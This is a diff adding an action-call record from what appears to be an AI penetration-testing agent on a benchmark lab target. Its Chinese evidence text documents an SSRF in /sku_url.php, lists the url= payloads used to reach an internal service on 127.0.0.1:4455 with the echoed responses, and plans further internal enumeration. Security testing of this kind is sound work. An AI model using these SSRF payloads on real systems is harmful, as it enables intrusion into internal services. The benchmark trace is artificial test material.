@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: save_evidence
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"save_evidence","artifact_path":"/home/djx/Agent/graduation project/result/yakit-home/xbow104/run_20261206-153746_pid1470107/aispace/1_session_20261206_e1a93/task_plan-task4347331d-b1a1-454d-a2af-00e0cec54ba6_搜索接口漏洞测试注入越权过滤绕过/tool_calls/16_do_http_request_ssrf_sku_transfer/result.json","evidence_content":"主体: http://127.0.0.1:8081/sku_url.php（SSRF）。动作: POST /sku_url.php，Content-Type application/x-www-form-urlencoded，参数 url=\u003c任意 URL\u003e，UA Chrome/83。观测（服务端拉取结果原样回显在 \"Fetched SKU Model\" div 内）:\n1) url=http://127.0.0.1:4455/ → 200，1139 字节，回显后端自述文档：\"SKU Model Service is running on port 4455.\"、\"Sku Service Remote Function - BETA Documentation.\"，列出 http://127.0.0.1:4455/sku_transfer（Transfer - view transfer between SKU）、http://127.0.0.1:4455/sku_validation（Validate a SKU number）、http://127.0.0.1:4455/sku_process（POST，参数 data = JPG file of the SKU number）。\n2) url=http://127.0.0.1:4455/sku_transfer → 200，795 字节，回显 JSON：{\"status\":\"success\",\"data\":[{\"sku\":\"TRF123\",\"description\":\"Transferred Item 1\",\"quantity\":97},{\"sku\":\"TRF456\",\"description\":\"Transferred Item 2\",\"quantity\":21},{\"sku\":\"TRF789\",\"description\":\"Transferred Item 3\",\"quantity\":85}]}。\n3) url=http://127.0.0.1:4455/sku_validation → 200，691 字节，回显 {\"status\":\"success\",\"data\":[{\"sku\":\"VAL123\",\"valid\":false},{\"sku\":\"VAL456\",\"valid\":true},{\"sku\":\"VAL789\",\"valid\":false}]}。\n4) url=http://127.0.0.1:4455/sku_process → 200，617 字节，回显 {\"status\":\"failure\",\"message\":\"No data received.\"}（该接口要求 POST data 字段，SSRF 仅发出 GET）。\n控制含义: sku_url.php 的 url 参数未做目标限制，可让服务端发起任意 HTTP 请求并把响应体回显给未认证用户，构成 SSRF；已借此读取内网 127.0.0.1:4455 上未对外暴露的 SKU Model Service 三个接口及数据。页面同时回显 Your IP address: 172.18.0.1 与后端地址，进一步暴露内网拓扑。后续可利用 SSRF 枚举该内网服务的其它路径与参数（如 sku_transfer 的查询参数），或尝试其它协议/端口。","identifier":"save_ssrf_sku_url","state_delta":"{\"edges\": [{\"from\": \"service:127.0.0.1:8081/sku_url\", \"to\": \"service:127.0.0.1:4455/http\", \"type\": \"accesses\"}, {\"from\": \"vulnerability:127.0.0.1:8081/sku_url/ssrf\", \"to\": \"service:127.0.0.1:8081/sku_url\", \"type\": \"derived_from\"}], \"nodes\": [{\"attributes\": {\"impact\": \"read internal HTTP service responses\", \"param\": \"url\", \"path\": \"/sku_url.php\", \"type\": \"SSRF\"}, \"id\": \"vulnerability:127.0.0.1:8081/sku_url/ssrf\", \"type\": \"vulnerability\"}, {\"attributes\": {\"endpoints\": \"/sku_transfer,/sku_validation,/sku_process\", \"port\": \"4455\", \"service\": \"SKU Model Service\"}, \"id\": \"service:127.0.0.1:4455/http\", \"type\": \"service\"}]}","tool_call_id":"call_01_duY3Q4BuqRP175YZHTkO4494","tool_name":"do_http_request"}
+```
+
